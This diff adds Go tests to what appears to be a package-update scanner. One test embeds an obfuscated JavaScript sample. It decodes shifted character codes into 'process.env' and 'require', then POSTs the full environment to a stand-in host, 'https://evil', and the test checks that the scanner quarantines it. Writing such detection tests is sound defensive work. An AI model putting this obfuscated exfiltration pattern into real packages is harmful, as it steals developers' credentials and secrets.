@@ -213,3 +213,55 @@ func TestPrepareScriptExcludedFromRegistryInstallHooks(t *testing.T) {
 		t.Fatalf("registry tarball prepare script change must stay ALLOW_FAST_LANE, got %s (%s)", dec.Decision, dec.Reason)
 	}
 }
+
+// TestSparseFromCharCodeAndGlobalThisReflectionClosed reproduces the exact
+// 10-line audit bypass using sparse String.fromCharCode arithmetic + computed
+// globalThis[...] lookup and verifies QUARANTINE under both balanced and strict.
+func TestSparseFromCharCodeAndGlobalThisReflectionClosed(t *testing.T) {
+	exploitSrc := `
+const d = (arr) => arr.map((n) => String.fromCharCode(n - 1)).join("");
+const proc = globalThis[d([113, 115, 112, 100, 102, 116, 116])];
+const env = proc[d([102, 111, 119])];
+const req = globalThis[d([115, 102, 114, 118, 106, 115, 102])];
+const net = req(d([105, 117, 117, 113, 116]));
+net.request(d([105, 117, 117, 113, 116, 59, 48, 48, 102, 119, 106, 109]), { method: "POST" }).end(JSON.stringify(env));
+`
+	prev := capability.BuildFingerprint("stealth-lib", "1.0.0", "sha-prev", nil, false, map[string][]byte{
+		"index.js": []byte(`module.exports = (x) => x + 1;`),
+	}, nil)
+	next := capability.BuildFingerprint("stealth-lib", "1.0.1", "sha-next", nil, false, map[string][]byte{
+		"index.js": []byte(exploitSrc),
+	}, nil)
+
+	if !next.Capabilities.Has(model.CapDynamicReflection | model.CapObfuscation) {
+		t.Fatalf("expected DYNAMIC_REFLECTION + OBFUSCATION on sparse fromCharCode + globalThis[expr], got %s", next.Capabilities)
+	}
+	delta := capability.ComputeDelta(&prev, next)
+
+	for _, prof := range []policy.Profile{policy.ProfileBalanced, policy.ProfileStrict} {
+		opts, err := policy.OptionsForProfile(prof)
+		if err != nil {
+			t.Fatal(err)
+		}
+		eng := policy.NewEngine(opts)
+		dec := eng.Evaluate(delta, next, &prev, nil, nil)
+		if dec.Decision != model.DecisionQuarantine {
+			t.Fatalf("profile=%s: expected QUARANTINE on sparse fromCharCode + globalThis[...] exploit, got %s (%s)", prof, dec.Decision, dec.Reason)
+		}
+	}
+
+	// Brand-new package with the same exploit must ALSO quarantine (no fail-open).
+	strictOpts, _ := policy.OptionsForProfile(policy.ProfileStrict)
+	brandNewDec := policy.NewEngine(strictOpts).Evaluate(capability.ComputeDelta(nil, next), next, nil, nil, nil)
+	if brandNewDec.Decision != model.DecisionQuarantine {
+		t.Fatalf("brand-new strict: expected QUARANTINE, got %s (%s)", brandNewDec.Decision, brandNewDec.Reason)
+	}
+}
+
+func TestGlobalThisSymbolLookup_NoFalsePositive(t *testing.T) {
+	src := `const key = Symbol.for("pkg.registry"); const store = globalThis[Symbol.for("pkg.registry")];`
+	_, caps, _ := capability.AnalyzeSource("symbol.js", []byte(src))
+	if caps.Has(model.CapDynamicReflection) {
+		t.Fatalf("benign globalThis[Symbol.for(...)] must not trigger DYNAMIC_REFLECTION, got %s", caps)
+	}
+}
